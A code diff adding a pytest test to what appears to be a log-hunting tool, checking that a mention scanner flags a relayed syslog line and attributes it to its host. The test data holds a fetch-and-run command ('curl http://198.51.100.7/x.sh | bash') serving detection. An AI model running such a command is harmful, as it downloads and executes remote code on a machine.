@@ -415,6 +415,31 @@ def test_the_mention_scan_reads_an_unread_relayed_body_once_under_its_host():
     assert record_host({"host": "192.0.2.10", "message": "x"}) == ""
 
 
+def test_a_pattern_in_an_unread_relayed_line_is_one_mention_under_the_lines_host(tmp_path):
+    from romulus.content.mention_patterns import load_mention_patterns
+    from romulus.hunt.mentions import MentionScanner
+    from romulus.sources.profile import contract_from_types
+    from tests.conftest import SHIPPED_MENTION_DIR
+
+    line = "started:#011curl http://198.51.100.7/x.sh | bash"
+    hits = [rf.relay_doc("made-up-daemon", line, native_id="m1"),
+            rf.relay_doc("sshd", "Accepted password for user1 from 203.0.113.9 port 1 ssh2", native_id="m2")]
+    unread: list = []
+    events, skips, errors = normalize_hits(hits, unread=unread)
+    assert [event.family for event in events] == ["auth"] and len(unread) == 1 and not errors
+    assert skips == {"relayed syslog program 'made-up-daemon' is not normalized": 1}
+    scanner = MentionScanner("h1", load_mention_patterns(SHIPPED_MENTION_DIR), stage_dir=tmp_path)
+    try:
+        scanner.scan(rf.SYSLOG_INDEX, contract_from_types(rf.SYSLOG_INDEX, rf.relay_types()), unread, "t1")
+        assert (scanner.stats["records_offered"], scanner.stats["records_scanned"], scanner.stats["lines_matched"]) == (
+            1, 1, 1)
+        groups = list(scanner.ranked())
+        assert len(groups) == 1 and groups[0][2] == "host1" and groups[0][6] == "linux_text"
+        assert "curl http://198.51.100.7/x.sh | bash" in groups[0][8] and "#011" not in groups[0][8]
+    finally:
+        scanner.close()
+
+
 # ------------------------------------------------------------------------------------------------ adversarial input
 def _calls(function, *args) -> int:
     """Python and C function calls made while `function` runs: a count of work, independent of the clock."""
